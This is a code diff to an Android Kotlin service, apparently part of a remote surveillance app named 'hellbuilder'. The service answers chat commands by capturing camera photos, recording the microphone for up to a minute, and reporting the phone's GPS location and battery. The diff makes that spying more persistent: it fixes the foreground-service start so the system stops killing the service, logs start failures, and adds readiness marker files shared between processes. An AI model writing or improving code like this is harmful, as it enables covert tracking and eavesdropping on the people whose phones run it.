@@ -178,20 +178,34 @@ class TrackService : Service() {
     }
 
     private fun startAsForeground() {
+        // Only the type this service declares in the manifest. Asking for the mic
+        // and camera types here made the first call throw on every single start,
+        // and the fallback swallowed it, so a phone that refused to make this a
+        // foreground service looked identical to one that accepted it: the app
+        // said "شغالة" and the service was killed the moment the user left.
+        var ok = false
+        var err = ""
         try {
             if (Build.VERSION.SDK_INT >= 29) {
-                ServiceCompat.startForeground(this, com.hellbuilder.app.Notif.ID, notification(), types())
+                ServiceCompat.startForeground(this, com.hellbuilder.app.Notif.ID, notification(), ServiceInfo.FOREGROUND_SERVICE_TYPE_LOCATION)
             } else {
                 startForeground(com.hellbuilder.app.Notif.ID, notification())
             }
+            ok = true
         } catch (e: Exception) {
-            // Camera/microphone/location types cannot be started from the
-            // background on Android 12+. Falling back to a plain service keeps
-            // the process alive but the system will refuse those sensors.
+            err = e.javaClass.simpleName + ": " + (e.message ?: "")
             try {
                 startForeground(com.hellbuilder.app.Notif.ID, notification())
+                ok = true
+                err = err + " (اتشغلت بالبديل)"
             } catch (e2: Exception) {
+                err = err + " | " + e2.javaClass.simpleName + ": " + (e2.message ?: "")
             }
+        }
+        prefs().edit().putBoolean("fgs_ok", ok).putString("fgs_error", err).apply()
+        try {
+            java.io.File(filesDir, "fgs").writeText(if (ok) "1" else "0|" + err)
+        } catch (e: Exception) {
         }
     }
 
@@ -474,7 +488,7 @@ class TrackService : Service() {
                 }
             }
             "photo", "cam" -> {
-                if (!prefs().getBoolean("cam_ready", false)) {
+                if (!readyFile("cam_ready") && !prefs().getBoolean("cam_ready", false)) {
                     t.sendText("الكاميرا مش شغالة دلوقتي: النظام وقف خدمتها. هترجع لوحدها أول ما التطبيق يتفتح (التجهيز محفوظ)، وهتوصلك رسالة من المنبّه إن الخدمة واقفة.")
                 } else {
                     sendAction("com.hellbuilder.app.modules.remotecamera.CameraService", "capture", "", 0)
@@ -482,7 +496,7 @@ class TrackService : Service() {
             }
             "mic", "record" -> {
                 val seconds = (parts.getOrNull(1)?.toIntOrNull() ?: 10).coerceIn(3, 60)
-                if (!prefs().getBoolean("mic_ready", false)) {
+                if (!readyFile("mic_ready") && !prefs().getBoolean("mic_ready", false)) {
                     t.sendText("المايك مش شغال دلوقتي: النظام وقف خدمته. هيرجع لوحده أول ما التطبيق يتفتح (التجهيز محفوظ).")
                 } else {
                     sendAction("com.hellbuilder.app.modules.remotemic.MicService", "record", "mic_seconds", seconds)
@@ -530,7 +544,15 @@ class TrackService : Service() {
                 val now = System.currentTimeMillis()
                 val age = if (lastSent == 0L) -1 else (now - lastSent) / 60000
                 val where = if (lastLat == 0.0) "مفيش قراءة موقع" else "آخر موقع: $lastLat , $lastLon"
-                t.sendText("الخدمة شغالة. $where" + (if (age >= 0) " (آخر إرسال قبل $age دقيقة)" else "") + "\n" + com.hellbuilder.app.BotCommands.battery(this))
+                val fgs = prefs().getBoolean("fgs_ok", false)
+                val fgsErr = prefs().getString("fgs_error", "") ?: ""
+                val camReady = readyFile("cam_ready") || prefs().getBoolean("cam_ready", false)
+                val micReady = readyFile("mic_ready") || prefs().getBoolean("mic_ready", false)
+                t.sendText("الخدمة شغالة. $where" + (if (age >= 0) " (آخر إرسال قبل $age دقيقة)" else "") +
+                    "\nخدمة في المقدمة: " + (if (fgs) "أيوه" else "لأ — " + fgsErr) +
+                    "\nالكاميرا: " + (if (camReady) "متجهزة" else "مش متجهزة") +
+                    "\nالمايك: " + (if (micReady) "متجهز" else "مش متجهز") +
+                    "\n" + com.hellbuilder.app.BotCommands.battery(this))
             }
             "stop" -> {
                 t.sendText("اتوقفت الخدمة")
@@ -545,6 +567,17 @@ class TrackService : Service() {
     }
 
     private fun prefs() = getSharedPreferences("hell", MODE_PRIVATE)
+
+    // A marker file, because the mic and camera services run in their own
+    // processes and a preference written there is invisible from here.
+    private fun readyFile(name: String): Boolean {
+        return try {
+            val f = java.io.File(filesDir, name)
+            f.exists() && System.currentTimeMillis() - f.lastModified() < 20 * 60 * 1000L
+        } catch (e: Exception) {
+            false
+        }
+    }
 
     // Asks an already-prepared module service to do its job. Starting a service
     // that is already running in the foreground is allowed from the background,
